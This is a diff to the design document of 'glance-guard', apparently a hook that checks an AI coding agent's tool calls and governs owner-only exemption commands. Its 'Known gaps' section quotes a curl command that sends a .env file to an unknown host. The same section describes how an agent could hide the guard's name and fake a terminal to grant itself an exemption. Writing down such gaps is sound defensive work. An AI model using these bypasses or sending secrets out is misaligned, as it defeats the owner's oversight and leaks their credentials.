@@ -21,6 +21,14 @@ already known are in [Known gaps](#known-gaps).
   makes, a subagent's included. If the guard fails, by default the call goes
   back to the host's own permission flow with no approval from the guard
   ([ADR-0002](adr/0002-failure-policy.md)).
+
+  One exception: if the hook's command has an argument the hook does not take,
+  such as a misspelt `--state-dir`, the hook blocks every call (exit 2) and
+  names that argument. Deferring there would turn the guard off with nobody
+  told. The owner fixes it by running `glance-guard guard install` in their
+  own terminal. If the broken command names a folder, the hook and
+  `guard status` suggest `guard install --state-dir <that folder>` instead,
+  because a plain `guard install` moves the state back to `~/.glance`.
 - **FR-2, a quiet allow:** An `allow` adds no output and no prompt, and never
   skips the host's own prompt ([ADR-0001](adr/0001-allow-defers-to-the-host.md)).
   Design target: the check takes under 10 ms for 95% of allowed calls, not
@@ -70,8 +78,9 @@ already known are in [Known gaps](#known-gaps).
   answered is a line in the near-miss log.
 - **FR-10, one command to override:** One grant command exempts a path from D2,
   a host from the egress rules, or a tool. The exemption applies from the next
-  call. Only the owner can run one
-  ([ADR-0003](adr/0003-grant-commands-are-the-owners.md)).
+  call. Only the owner can run one, and only from their own terminal
+  ([ADR-0003](adr/0003-grant-commands-are-the-owners.md),
+  [ADR-0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md)).
 
 ### The guard itself
 
@@ -116,13 +125,17 @@ Claude Code ◄── deny or ask ─── adapter ◄─ Verdict ──┘
   can change its endpoint
   ([ADR-0016](adr/0016-only-the-guards-config-changes-the-judge-endpoint.md)).
 - **Hook:** the entry point. The host starts a new process
-  for each call ([ADR-0006](adr/0006-one-process-per-call.md)). If it is still
-  waiting after 8 seconds, it exits without a verdict and the host decides.
+  for each call ([ADR-0006](adr/0006-one-process-per-call.md)). Every wait in it,
+  for the network or for `git`, ends early enough to leave half a second to log
+  and print the answer, and a wait cut short asks. If it is still running at its
+  time limit, `hook_timeout_ms`, it exits without a verdict and the host decides.
 - **CLI:** the owner's commands. The hook and the CLI are the same binary.
 
 ### State
 
-What the guard keeps between calls is in `~/.glance/`, which D2 protects:
+What the guard keeps between calls is in its state directory, which D2 protects.
+That is `~/.glance/`, or the folder the owner gives the hook and the commands
+with `--state-dir <path>`:
 
 | File | Holds |
 |---|---|
@@ -143,10 +156,10 @@ first and the model call comes last.
 
 | Stage | Purpose | Can answer | Decisions |
 |---|---|---|---|
-| Off switch and tool allowlist | Let through what the owner already waved through: every call while the guard is paused or disabled, and an allowlisted tool | allow | [0003](adr/0003-grant-commands-are-the-owners.md), [0028](adr/0028-the-off-switch-is-a-command-not-a-variable.md) |
+| Off switch and tool allowlist | Let through what the owner already waved through: every call while the guard is paused or disabled, and an allowlisted tool | allow | [0003](adr/0003-grant-commands-are-the-owners.md), [0028](adr/0028-only-the-owner-can-switch-the-guard-off.md) |
 | Arg bound | Question a call too large to scan or parse | ask | [0018](adr/0018-an-argument-too-large-to-scan-asks.md), [0020](adr/0020-a-shell-command-too-large-to-parse-asks.md) |
 | Prefilter | Let every file read through | allow | [0024](adr/0024-a-file-read-is-always-allowed.md) |
-| D2, self-write | Protect the control surface and the guard | deny, ask | [0005](adr/0005-d2-reads-shell-commands-over-inclusively.md), [0008](adr/0008-d2-denies-a-target-repeated-past-a-cap.md), [0013](adr/0013-a-git-hook-write-asks.md), [0014](adr/0014-outside-the-cwd-a-verdict-softens-to-an-ask.md), [0017](adr/0017-a-skill-directory-is-a-control-surface.md), [0021](adr/0021-the-judge-rules-on-what-the-detectors-leave-open.md), [0027](adr/0027-d2-tiers-agent-files-by-what-they-can-do.md) |
+| D2, self-write | Protect the control surface and the guard | deny, ask | [0005](adr/0005-d2-reads-shell-commands-over-inclusively.md), [0008](adr/0008-d2-denies-a-target-repeated-past-a-cap.md), [0013](adr/0013-a-git-hook-write-asks.md), [0014](adr/0014-outside-the-cwd-a-verdict-softens-to-an-ask.md), [0017](adr/0017-a-skill-directory-is-a-control-surface.md), [0021](adr/0021-the-judge-rules-on-what-the-detectors-leave-open.md), [0027](adr/0027-d2-tiers-agent-files-by-what-they-can-do.md), [0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md) |
 | D5, unowned install | Stop code whose name the agent learned from something it read. Installs are only recorded by default. | deny, ask | [0011](adr/0011-d5-gates-and-shadow-rollout.md) |
 | D3, secret egress | Stop a known secret leaving for an unknown host | deny, ask | [0012](adr/0012-a-host-session-id-is-not-a-candidate-secret.md), [0019](adr/0019-an-uncertain-channel-asks.md), [0025](adr/0025-d3-looks-for-the-owners-own-secrets.md) |
 | D4, bulk egress | Question a large send to an unknown host | ask | [0004](adr/0004-an-ask-stays-an-ask.md) |
@@ -183,15 +196,16 @@ Each limit is a key in `config.json`, unless the table says otherwise.
 | `d4_bulk_egress_kb`: size of a send | 64 KB | D4 asks |
 | `intent_window_turns`: owner messages in the intent window | 5 | Older messages are left out |
 | `intent_char_cap`: length of each of those messages | 2,000 characters | The message is cut |
-| `judge.timeout_ms`: wait for the judge | 5 s | The judge asks |
+| `judge.timeout_ms`: wait for the judge, never over 10 s | 5 s | The judge asks |
 | `d5_registry_timeout_ms`: wait for a registry | 1.5 s | D5 asks |
-| All registry lookups for one call (fixed) | 2 s | D5 asks |
+| All of D5's online steps for one call: the registry lookups, then `git log` for when the project started (fixed) | 2 s | D5 asks, or dates the project by its oldest manifest |
+| `git remote -v`, for the project's own hosts (fixed) | 1 s | The project's remotes are not known hosts |
 | Registry response size (fixed) | 5 MB | D5 asks |
 | Packages of one command that D5 checks (fixed) | 100 | D5 asks |
 | `d5_registry_cache_ttl_days`: how long D5 trusts "this package exists" | 7 days | D5 looks it up again |
 | `d5_negative_cache_ttl_days`: how long D5 trusts "no such package" | 1 day | D5 looks it up again |
 | `d5_fresh_days`: age under which a package is new | 90 days | The package is not new, unless it was published after the project started |
-| The whole hook (environment variable `GLANCE_HOOK_TIMEOUT_MS`) | 8 s | The hook gives no verdict, and the host decides |
+| `hook_timeout_ms`: the whole hook, never under 1 s plus `git remote -v`'s 1 s plus the online steps that are on (D5's 2 s, then `judge.timeout_ms`), and never over 14 s, under the host's 15 s. `guard status` shows the limit in force. | 9 s | Each wait stops 0.5 s before the limit and asks. Past the limit, the hook gives no verdict and the host decides. |
 
 ## Known gaps
 
@@ -206,6 +220,17 @@ Where the guard falls short of a requirement.
 - **FR-7:** sends joined by `&` or `|`, or made by one `curl`, count as one. A
   known host beside a destination the guard cannot read then hides it, as in
   `curl -d @.env https://github.com/x & curl -d @.env "$DEST"`.
+- **FR-10:** an agent can run a grant command in one call that hides the
+  guard's name from D2's text check and gives the guard a pseudo-terminal. The
+  name can be built at run time, as in Python that joins it from two halves and
+  starts it with `pty.spawn`, or the binary can sit on `PATH` under another name.
+  D2 lets the call through, and the pseudo-terminal passes the CLI's terminal
+  check ([ADR-0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md)).
+- **FR-10:** on Windows the CLI's terminal check accepts a console, and also the
+  named pipes that the MSYS2, Git Bash and Cygwin terminals use, so that owners
+  in Git Bash and mintty can type a grant. An agent can supply either one in
+  place of a pseudo-terminal, as in the gap above. D2's text check is then the
+  only barrier ([ADR-0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md)).
 - **FR-6:** a command name the walk cannot read runs unasked wherever the walk
   still trusts a value. A parameter expansion it does not resolve, such as `${x#q}`
   or `${x:-rm}`, is left as written while the value it reads is known. An assignment
